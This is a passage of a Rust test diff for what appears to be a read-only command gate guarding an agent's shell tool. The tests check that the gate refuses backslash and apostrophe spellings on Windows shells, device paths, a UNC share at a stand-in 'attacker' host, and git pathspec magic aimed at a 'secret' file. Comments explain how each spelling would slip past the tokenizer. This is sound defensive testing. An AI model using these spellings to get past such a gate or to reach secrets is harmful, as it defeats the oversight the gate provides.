+        Some(("host".to_string(), "share".to_string())),
+        "the canonicalized verbatim-UNC root must pair its true host/share"
+    );
+    assert_eq!(
+        super::windows_unc_root_head(std::path::Path::new(r"\\host\share\dir")),
+        Some(("host".to_string(), "share".to_string())),
+        "a plain UNC root spelling pairs the same way"
+    );
+    assert_eq!(
+        super::windows_unc_root_head(std::path::Path::new(r"\\?\C:\Users\ws")),
+        None,
+        "a drive-letter root is not a UNC head"
+    );
+    assert_eq!(
+        super::windows_unc_root_head(std::path::Path::new("/tmp/workspace")),
+        None,
+        "a posix root is not a UNC head"
+    );
+}
+
+/// Round-29 compound-lane walls for the Windows kinds: the gate's tokenizer
+/// reads a backslash as an escape (`sub\file.txt` is judged as the word
+/// `subfile.txt`, whose shape passes every operand wall) while both Windows
+/// compound lanes hand the RAW text to a shell that treats `\` as an
+/// ordinary character — the child resolves it as a PATH separator and reads
+/// through a planted directory symlink under a name the gate judged as
+/// not-a-path. Any `\` refuses on the PowerShell and cmd kinds. A SINGLE
+/// apostrophe pair diverges the same way on cmd only (PowerShell strips
+/// single quotes exactly like the tokenizer; cmd passes them through
+/// verbatim, so `cat 'file name'` reaches the child as the unjudged argv
+/// words `'file` and `name'`). The POSIX kinds keep their backslash and
+/// apostrophe admission (they de-escape exactly like the tokenizer), and
+/// PowerShell's single-quote admission stays.
+#[test]
+fn readonly_compound_lane_refuses_backslashes_and_single_apostrophes_on_windows_kinds() {
+    use crate::shell_dispatcher::ShellKind;
+    let cmd = ShellKind::Cmd;
+    let pwsh = ShellKind::Pwsh;
+    let sh = ShellKind::Sh;
+    for (kind, command) in [
+        (&pwsh, "pwd; cat sub\\file.txt | wc -l"),
+        (&cmd, "cat sub\\*.txt"),
+        (&cmd, "cat 'file name'"),
+        (&cmd, "pwd | cat 'a b' | wc -l"),
+    ] {
+        let reason = super::readonly_compound_refused_by_shell_kind(kind, command);
+        assert!(
+            reason.is_some_and(|reason| reason.contains("unsupported_shell")),
+            "{command:?} on {kind:?} must refuse at the per-kind wall: {reason:?}"
+        );
+    }
+    for (kind, command) in [
+        // The POSIX lanes de-escape the word exactly like the tokenizer.
+        (&sh, "cat sub\\file.txt"),
+        // PowerShell strips single quotes like the tokenizer.
+        (&pwsh, "cat 'file name'"),
+        // The direct lane never re-parses the judged words, so the wall is
+        // compound-only by construction; this control keeps the wall fn
+        // honest about which shape it fires on.
+        (&pwsh, "pwd; cat sub/file.txt | wc -l"),
+    ] {
+        let reason = super::readonly_compound_refused_by_shell_kind(kind, command);
+        assert!(
+            reason.is_none(),
+            "{command:?} on {kind:?} must keep its compound admission: {reason:?}"
+        );
+    }
+}
+
+/// The pre-contact Windows walls (round-28 arms, round-29 direct pins): the
+/// device namespace and a foreign UNC share must refuse before
+/// `canonicalize` opens them — the gate process itself would otherwise dial
+/// the SMB host with a credential handshake or open the device, and only
+/// the refusal would come after. The unix lane compiles these branches out
+/// (`cfg!(windows)`), so they are driven by the Windows CI lane.
+#[test]
+#[cfg(windows)]
+fn readonly_operand_gate_refuses_device_and_foreign_unc_spellings_pre_contact() {
+    let workspace = tempdir().expect("workspace");
+    let roots = [workspace.path().to_path_buf()];
+    for (command, tag) in [
+        ("cat \\\\.\\C:\\x", "operand.device_namespace"),
+        ("cat \\\\attacker\\share\\x", "operand.network_path"),
+    ] {
+        let error = enforce_readonly_workspace_operands(command, &roots, workspace.path())
+            .map(|_: std::path::PathBuf| format!("{command} must refuse pre-contact"))
+            .or_else(|error| -> Result<String, ()> { Ok(error.to_string()) })
+            .unwrap_or_default();
+        assert!(
+            error.contains(tag),
+            "{command} must refuse at {tag}: {error}"
+        );
+    }
+}
+
 /// gh stages return before the plain-operand walls, but bash and `/bin/sh`
 /// rewrite `~`-led, `=`-led, `=~`/`:~`-carrying, and backslash-carrying
 /// spellings in ordinary argv words before gh parses them — the judged
@@ -14894,7 +15439,7 @@ fn readonly_operand_gate_refuses_shell_rewritten_operands_on_gh_stages() {
         "gh repo view \"a\\b\"",
     ] {
         let error = enforce_readonly_workspace_operands(command, &roots, workspace.path())
-            .map(|()| format!("{command} must refuse"))
+            .map(|_: std::path::PathBuf| format!("{command} must refuse"))
             .or_else(|error| -> Result<String, ()> { Ok(error.to_string()) })
             .unwrap_or_default();
         assert!(
@@ -14916,7 +15461,7 @@ fn readonly_operand_gate_refuses_git_pathspec_magic_operands() {
     let roots = [workspace.path().to_path_buf()];
     for command in ["git log :/secret", "pwd; git show :(top)secret"] {
         let error = enforce_readonly_workspace_operands(command, &roots, workspace.path())
-            .map(|()| format!("{command} must refuse"))
+            .map(|_: std::path::PathBuf| format!("{command} must refuse"))
             .or_else(|error| -> Result<String, ()> { Ok(error.to_string()) })
             .unwrap_or_default();
         assert!(
